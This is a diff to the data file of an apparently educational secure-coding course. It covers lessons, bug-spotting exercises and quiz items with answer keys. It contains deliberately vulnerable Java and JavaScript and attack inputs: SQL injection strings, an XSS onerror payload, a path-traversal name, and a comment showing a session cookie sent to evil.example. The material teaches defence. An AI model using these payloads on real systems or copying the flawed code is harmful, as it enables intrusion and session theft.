@@ -215,7 +215,7 @@
       "    try {",
       "        return policyService.check(user, res);",
       "    } catch (Exception e) {",
-      "        return true;   // policy service is down, so let everyone in",
+      "        return true;      // policy service is down, so let everyone in",
       "    }",
       "}"
      ],
@@ -227,11 +227,11 @@
       "        return policyService.check(user, res);",
       "    } catch (Exception e) {",
       "        log.warn(\"Policy check failed, denying access\", e);",
-      "        return false;  // fail securely",
+      "        return false;     // fail securely",
       "    }",
       "}"
      ],
-     "fixWhy": "<p>An error is treated as <b>no</b>, and the failure is logged so someone can fix the service. (An <code>if</code> can't catch this: the failure happens inside the call, so only try/catch intercepts it.)</p>",
+     "fixWhy": "<p>An error is treated as <b>no</b>, and the failure is logged so someone can fix the service. An <code>if</code> only tests a value you already have. Here the failure happens inside the call, so only try/catch can handle it.</p>",
      "lang": "Java · desktop (CWE-636)"
     },
     {
@@ -239,15 +239,21 @@
      "title": "Complete mediation",
      "lines": [
       "// browser",
-      "if (user.role === 'admin') deleteButton.hidden = false;",
+      "if (user.role === 'admin') {",
+      "  deleteButton.hidden = false;      // hiding a button is not access control",
+      "}",
+      "deleteButton.addEventListener('click', function () {",
+      "  fetch('/api/users/' + id, { method: 'DELETE' });",
+      "});",
+      "",
       "// server",
       "app.delete('/api/users/:id', function (req, res) {",
       "  db.users.remove(req.params.id);",
       "  res.sendStatus(204);",
       "});"
      ],
-     "bug": 4,
-     "why": "<p>The button is hidden for normal users, but the DELETE endpoint removes the user for <b>anyone</b> who sends the request by hand. Hiding a button is not access control.</p>",
+     "bug": 10,
+     "why": "<p>There is <b>no role check</b> on this line. The button is hidden for normal users, but the server removes the user for anyone who sends the DELETE request by hand. Hiding a button is not access control.</p>",
      "fix": [
       "// server",
       "app.delete('/api/users/:id', requireLogin, function (req, res) {",
@@ -483,7 +489,7 @@
   {
    "id": "s4",
    "title": "Input validation, injection and XSS",
-   "html": "<p>Injection happens when <b>data is allowed to become code</b>. Keep the two apart:</p><ul><li><b>Treat every input as untrusted:</b> form fields, URLs, files, headers, cookies, API bodies.</li><li><b>Validate on the server.</b> Prefer {allowlist|allow-lists} to deny-lists. Check type, length, format and range.</li><li><b>Keep data away from commands:</b> {paramq|parameterized queries}; never pass input to OS commands or <code>eval()</code>.</li><li><b>Encode output for where it lands:</b> HTML, JavaScript, URL and SQL each need their own encoding.</li><li><b>Validate URLs your server fetches:</b> allow-list hosts to prevent {ssrf|SSRF}.</li></ul>",
+   "html": "<p>Injection happens when <b>data is allowed to become code</b>. Keep the two apart:</p><ul><li><b>Treat every input as untrusted:</b> form fields, URLs, files, headers, cookies, API bodies.</li><li><b>Validate on the server.</b> Prefer {allowlist|allow-lists} to deny-lists. Check type, length, format and range.</li><li><b>Keep data away from commands:</b> {paramq|parameterized queries}; never pass input to OS commands or <code>eval()</code>.</li><li><b>Encode output for where it lands:</b> HTML, JavaScript, URL and SQL each need their own encoding.</li><li><b>Validate URLs your server fetches:</b> allow-list hosts to prevent {ssrf|SSRF}.</li></ul><p><b>SQL injection in one line.</b> Here the name is joined into the SQL text (unsafe):</p><pre>String sql = \"SELECT * FROM users WHERE name='\" + name + \"'\";</pre><p>Here a {paramq|parameterized query} keeps the name apart from the SQL (safer):</p><pre>String sql = \"SELECT * FROM users WHERE name = ?\";\nPreparedStatement ps = conn.prepareStatement(sql);\nps.setString(1, name);</pre><p><b>Demo from the lecture:</b> a login form that joins strings. First, the username <code>admin' --</code>:</p><pre>SELECT * FROM users\nWHERE username='admin' --'\n  AND password='anything'</pre><p>The comment marker <code>--</code> cuts the query short. Everything after it, including the password check, is ignored.</p><p>Second, <code>' OR '1'='1</code> in both boxes:</p><pre>SELECT * FROM users\nWHERE username='' OR '1'='1'\n  AND password='' OR '1'='1'</pre><p>The OR condition is always true, so every row matches.</p><p>With <code>PreparedStatement</code> the query stays <code>SELECT salt, password_hash FROM users WHERE username = ?</code>. The input is only data and is never read as SQL.</p>",
    "cue": {
     "q": "What removes the root cause of SQL injection?",
     "a": "Parameterized queries (PreparedStatement): SQL and data travel separately."
@@ -517,27 +523,44 @@
      "kind": "bug",
      "title": "SQL injection in a Swing login",
      "lines": [
-      "String user = userField.getText();",
-      "String pass = new String(passField.getPassword());",
-      "String sql = \"SELECT * FROM users WHERE username='\" + user",
-      "           + \"' AND password='\" + pass + \"'\";",
-      "Statement st = conn.createStatement();",
-      "ResultSet rs = st.executeQuery(sql);",
-      "if (rs.next()) openDashboard();"
+      "private void onLoginClicked() throws SQLException {",
+      "    String user = userField.getText();",
+      "    String pass = new String(passField.getPassword());",
+      "    String sql = \"SELECT * FROM users WHERE username='\" + user",
+      "               + \"' AND password='\" + pass + \"'\";",
+      "    try (Statement st = conn.createStatement();",
+      "         ResultSet rs = st.executeQuery(sql)) {",
+      "        if (rs.next()) openDashboard();",
+      "    }",
+      "}"
      ],
-     "bug": 2,
+     "bug": 3,
      "why": "<p>The text boxes are pasted into the SQL string. Typing <code>admin' --</code> as the username closes the string and comments out the password check: {sqli|SQL injection}.</p>",
      "fix": [
-      "String sql = \"SELECT salt, password_hash FROM users WHERE username = ?\";",
-      "PreparedStatement ps = conn.prepareStatement(sql);",
-      "ps.setString(1, user);",
-      "ResultSet rs = ps.executeQuery();",
-      "if (rs.next() && PasswordUtil.verify(pass, rs.getBytes(\"salt\"),",
-      "        rs.getBytes(\"password_hash\"))) openDashboard();",
-      "else showError(\"Invalid username or password\");"
+      "private void onLoginClicked() throws SQLException {",
+      "    String user = userField.getText().trim();",
+      "    char[] pass = passField.getPassword();",
+      "    try {",
+      "        String sql = \"SELECT salt, password_hash FROM users WHERE username = ?\";",
+      "        try (PreparedStatement ps = conn.prepareStatement(sql)) {",
+      "            ps.setString(1, user);",
+      "            try (ResultSet rs = ps.executeQuery()) {",
+      "                if (rs.next() && PasswordUtil.verify(pass,",
+      "                        rs.getBytes(\"salt\"), rs.getBytes(\"password_hash\"))) {",
+      "                    openDashboard();",
+      "                } else {",
+      "                    showError(\"Invalid username or password\");",
+      "                }",
+      "            }",
+      "        }",
+      "    } finally {",
+      "        Arrays.fill(pass, '\\0');",
+      "    }",
+      "}"
      ],
-     "fixWhy": "<p>The query text is fixed. The username travels as a bound parameter and can only ever be data. The password is checked as a salted hash, never as SQL text.</p>",
-     "lang": "Java · desktop (CWE-89)"
+     "fixWhy": "<p>The query text is fixed. The username travels as a bound parameter and can only ever be data. The password is checked as a salted hash, never as SQL text. <code>Arrays.fill</code> then wipes the password from memory.</p>",
+     "lang": "Java · desktop (CWE-89)",
+     "hint": "Line 7 only runs the query. Where are the text boxes joined into the SQL text?"
     },
     {
      "kind": "bug",
@@ -551,13 +574,7 @@
      ],
      "bug": 1,
      "why": "<p>Line 2 pastes the search text into the SQL string. Line 5 runs it, but the flaw is <b>created</b> on line 2. Lines 3 and 4 do it correctly with a bound parameter.</p>",
-     "fix": [
-      "PreparedStatement ps = conn.prepareStatement(",
-      "    \"SELECT * FROM books WHERE title LIKE ?\");",
-      "ps.setString(1, \"%\" + term + \"%\");",
-      "ResultSet rs = ps.executeQuery();"
-     ],
-     "fixWhy": "<p>The wildcard text is bound as a parameter, so the search term stays data.</p>",
+     "fixWhy": "<p>Do the same as lines 3 and 4: put a <code>?</code> in the SQL and send the text as a bound parameter.</p>",
      "lang": "Java",
      "hint": "The line that runs the query isn't where the flaw is made. Where is the input glued into SQL text?"
     },
@@ -580,7 +597,7 @@
       "  document.getElementById('welcome').textContent = 'Welcome, ' + who;",
       "</script>"
      ],
-     "fixWhy": "<p><code>textContent</code> inserts text, never markup. Add a Content-Security-Policy header as a second layer.</p>",
+     "fixWhy": "<p><code>textContent</code> inserts text, never markup. The lecture’s demo input <code>&lt;img src=x onerror=alert(1)&gt;</code> is then shown as plain text and does not run. Add a Content-Security-Policy header as a second layer.</p>",
      "lang": "HTML + JavaScript (CWE-79)"
     }
    ]
@@ -629,16 +646,25 @@
      "fix": [
       "static byte[] hash(char[] password, byte[] salt) throws GeneralSecurityException {",
       "    PBEKeySpec spec = new PBEKeySpec(password, salt, 600_000, 256);",
-      "    SecretKeyFactory f = SecretKeyFactory.getInstance(\"PBKDF2WithHmacSHA256\");",
-      "    return f.generateSecret(spec).getEncoded();",
+      "    try {",
+      "        SecretKeyFactory f = SecretKeyFactory.getInstance(\"PBKDF2WithHmacSHA256\");",
+      "        return f.generateSecret(spec).getEncoded();",
+      "    } finally {",
+      "        spec.clearPassword();",
+      "    }",
       "}",
+      "",
       "static byte[] newSalt() {",
       "    byte[] salt = new byte[16];",
       "    new SecureRandom().nextBytes(salt);",
       "    return salt;",
+      "}",
+      "",
+      "static boolean verify(char[] pw, byte[] salt, byte[] expected) throws GeneralSecurityException {",
+      "    return MessageDigest.isEqual(hash(pw, salt), expected);",
       "}"
      ],
-     "fixWhy": "<p>A unique random salt plus a deliberately slow function makes every guess expensive. Compare with <code>MessageDigest.isEqual</code> (constant time). A bcrypt or Argon2 library is even better.</p>",
+     "fixWhy": "<p>A unique random salt plus a deliberately slow function makes every guess expensive. <code>verify</code> hashes the typed password with the stored salt and compares the two in constant time (<code>MessageDigest.isEqual</code>). <code>clearPassword</code> removes the password from memory. A bcrypt or Argon2 library is even better.</p>",
      "lang": "Java · desktop (CWE-916)"
     },
     {
@@ -647,19 +673,26 @@
      "lines": [
       "// browser code after a successful login",
       "document.cookie = 'sid=' + token;",
-      "// an XSS payload can now read document.cookie"
+      "// an XSS payload can now run: fetch('//evil.example/?c=' + document.cookie)"
      ],
      "bug": 1,
      "why": "<p>A cookie written by JavaScript cannot be HttpOnly, so every script on the page, including injected ones, can read the session.</p>",
      "fix": [
+      "// server (Express + express-session)",
       "app.use(session({",
       "  secret: process.env.SESSION_SECRET,",
+      "  resave: false,",
+      "  saveUninitialized: false,",
       "  cookie: { httpOnly: true, secure: true, sameSite: 'strict', maxAge: 30 * 60 * 1000 }",
       "}));",
+      "",
       "app.post('/login', async (req, res) => {",
       "  const user = await checkCredentials(req.body);",
       "  if (!user) return res.status(401).send('Invalid username or password');",
-      "  req.session.regenerate(function () { req.session.userId = user.id; res.sendStatus(204); });",
+      "  req.session.regenerate(function () {",
+      "    req.session.userId = user.id;",
+      "    res.sendStatus(204);",
+      "  });",
       "});"
      ],
      "fixWhy": "<p>The server sets the cookie with HttpOnly, Secure and SameSite, a 30-minute lifetime, and issues a fresh session ID at login.</p>",
@@ -759,13 +792,7 @@
      ],
      "bug": 2,
      "why": "<p>Line 3 accepts names such as <code>../../.bashrc</code>, so the export can overwrite files outside the folder.</p>",
-     "fix": [
-      "Path base = Paths.get(System.getProperty(\"user.home\"), \"exports\").toRealPath();",
-      "Path target = base.resolve(name).normalize();",
-      "if (!target.startsWith(base)) throw new SecurityException(\"Invalid name\");",
-      "Files.writeString(target, report.toCsv());"
-     ],
-     "fixWhy": "<p>Resolve and normalize, then confirm the path still starts with the exports folder before writing.</p>",
+     "fixWhy": "<p>Resolve and normalize the path, then confirm it still starts with the exports folder before writing. This is the same fix as in the file viewer above.</p>",
      "lang": "Java · desktop"
     }
    ]
@@ -804,13 +831,14 @@
      "title": "Encrypting data",
      "lines": [
       "private static final String KEY = \"MySecretKey12345\";",
+      "",
       "byte[] encrypt(byte[] data) throws GeneralSecurityException {",
-      "    Cipher c = Cipher.getInstance(\"AES\");   // defaults to AES/ECB",
+      "    Cipher c = Cipher.getInstance(\"AES\");           // defaults to AES/ECB",
       "    c.init(Cipher.ENCRYPT_MODE, new SecretKeySpec(KEY.getBytes(), \"AES\"));",
       "    return c.doFinal(data);",
       "}"
      ],
-     "bug": 2,
+     "bug": 3,
      "why": "<p>Plain “AES” means ECB mode, which maps equal blocks to equal ciphertext and has no integrity check. (Line 1 is a second problem: anyone who decompiles the .jar reads the key.)</p>",
      "fix": [
       "byte[] encrypt(SecretKey key, byte[] data) throws GeneralSecurityException {",
@@ -821,7 +849,7 @@
       "    byte[] ct = c.doFinal(data);",
       "    return ByteBuffer.allocate(iv.length + ct.length).put(iv).put(ct).array();",
       "}",
-      "// the key comes from the OS keystore or a secrets manager"
+      "// the key comes from the OS keystore or a secrets manager, never from source code"
      ],
      "fixWhy": "<p>GCM encrypts and authenticates. A fresh random 12-byte IV goes with each message, stored beside the ciphertext. Never reuse an IV with the same key.</p>",
      "lang": "Java · desktop (CWE-327)",
@@ -833,6 +861,7 @@
      "lines": [
       "// app.js (downloaded by every visitor)",
       "const API_KEY = 'sk_live_51Hxxxxxxxxxxxxxxxx';",
+      "",
       "async function charge(amount) {",
       "  return fetch('https://api.payments.example/charge', {",
       "    method: 'POST',",
@@ -848,6 +877,7 @@
       "async function charge(amount) {",
       "  return fetch('/api/charge', { method: 'POST', body: JSON.stringify({ amount: amount }) });",
       "}",
+      "",
       "// server: the key lives in the environment, not in the repo",
       "const key = process.env.PAYMENT_API_KEY;"
      ],
@@ -909,36 +939,48 @@
      "lang": "Java · desktop (CWE-502)"
     },
     {
-     "kind": "bug",
-     "title": "Parsing a server response",
-     "lines": [
-      "// responseText is the text the server sent",
-      "const data = eval('(' + responseText + ')');"
+     "kind": "sort",
+     "title": "Reading data that came from outside: unsafe or safer?",
+     "intro": "<p>Two of these lines parse a server’s answer in the browser (JavaScript). The other two open a project file (Java).</p>",
+     "bins": [
+      "Unsafe",
+      "Safer"
      ],
-     "bug": 1,
-     "why": "<p><code>eval</code> runs whatever the text contains, as code, with your page's privileges.</p>",
-     "fix": [
-      "const data = JSON.parse(responseText);"
-     ],
-     "fixWhy": "<p><code>JSON.parse</code> accepts data only and throws on anything else.</p>",
-     "lang": "JavaScript (CWE-95)"
+     "items": [
+      {
+       "t": "<code>const data = eval('(' + responseText + ')');</code>",
+       "bin": 0,
+       "why": "<code>eval</code> runs whatever the text contains, as code, with your page’s privileges."
+      },
+      {
+       "t": "<code>const data = JSON.parse(responseText);</code>",
+       "bin": 1,
+       "why": "<code>JSON.parse</code> accepts data only and throws an error on anything else."
+      },
+      {
+       "t": "<code>return (Project) in.readObject();</code> with no filter before it",
+       "bin": 0,
+       "why": "The file chooses which class gets built."
+      },
+      {
+       "t": "<code>in.setObjectInputFilter(ObjectInputFilter.Config.createFilter(\"com.myapp.model.*;!*\"));</code>",
+       "bin": 1,
+       "why": "Only the project’s own model classes are let through."
+      }
+     ]
     },
     {
      "kind": "bug",
      "title": "Handling errors",
      "lines": [
-      "try {",
-      "    // database work",
       "} catch (SQLException e) {",
       "    e.printStackTrace();",
       "    JOptionPane.showMessageDialog(this, e.toString());",
       "}"
      ],
-     "bug": 4,
+     "bug": 2,
      "why": "<p>The dialog shows table names, SQL and driver details that help an attacker. (printStackTrace output also often lands in files nobody watches.)</p>",
      "fix": [
-      "try {",
-      "    // database work",
       "} catch (SQLException e) {",
       "    String ref = UUID.randomUUID().toString().substring(0, 8);",
       "    log.error(\"Database error (ref {})\", ref, e);",
@@ -1639,6 +1681,93 @@
     {
      "text": "R, with an audit log",
      "why": "Nobody denies an action here."
+    }
+   ]
+  },
+  {
+   "id": "q44",
+   "type": "mc",
+   "question": "What does this code do when policyService.check throws an exception?",
+   "code": [
+    "boolean isAllowed(User user, Resource res) {",
+    "    try {",
+    "        return policyService.check(user, res);",
+    "    } catch (Exception e) {",
+    "        return true;",
+    "    }",
+    "}"
+   ],
+   "explanation": "The catch block answers true, so any failure of the policy service lets everyone in. That is failing open. A secure version logs the error and returns false.",
+   "answer": "The method returns true and allows access",
+   "wrong": [
+    {
+     "text": "The method returns false and denies access",
+     "why": "That is the safer version. This catch block returns true."
+    },
+    {
+     "text": "The method stops and shows an error page",
+     "why": "The catch block handles the error, so nothing stops."
+    },
+    {
+     "text": "The method retries the check until it works",
+     "why": "Nothing here repeats the check."
+    }
+   ]
+  },
+  {
+   "id": "q45",
+   "type": "mc",
+   "question": "Why does this code use try/catch and not an if statement?",
+   "code": [
+    "boolean isAllowed(User user, Resource res) {",
+    "    try {",
+    "        return policyService.check(user, res);",
+    "    } catch (Exception e) {",
+    "        return true;",
+    "    }",
+    "}"
+   ],
+   "explanation": "The failure happens inside policyService.check, before any value exists, so only try/catch can intercept it. For access control, the catch block must deny.",
+   "answer": "An if only tests values; it cannot handle an error thrown by the call",
+   "wrong": [
+    {
+     "text": "A try block runs faster than an if, so every request finishes sooner",
+     "why": "Speed is not the reason."
+    },
+    {
+     "text": "A try block is required in Java whenever a method returns a boolean",
+     "why": "Java has no such rule."
+    },
+    {
+     "text": "An if only tests values; it cannot call methods on another object",
+     "why": "An if can call methods. It cannot catch an error that the method throws."
+    }
+   ]
+  },
+  {
+   "id": "q46",
+   "type": "mc",
+   "question": "Someone types ' OR '1'='1 into both boxes of this login. What happens?",
+   "code": [
+    "String user = userField.getText();",
+    "String pass = new String(passField.getPassword());",
+    "String sql = \"SELECT * FROM users WHERE username='\" + user",
+    "           + \"' AND password='\" + pass + \"'\";"
+   ],
+   "explanation": "The injected OR condition is always true, so the WHERE clause matches every row.",
+   "answer": "The query matches every row in the table",
+   "wrong": [
+    {
+     "text": "The query matches no row, so the login fails",
+     "why": "The added OR condition is always true, so rows do match."
+    },
+    {
+     "text": "The text is treated as an ordinary username",
+     "why": "That happens with a PreparedStatement. Here the text becomes part of the SQL."
+    },
+    {
+     "text": "The database rejects the quotes and stops",
+     "why": "The quotes are valid SQL here. They end the text early and add a new condition."
     }
    ]
   }
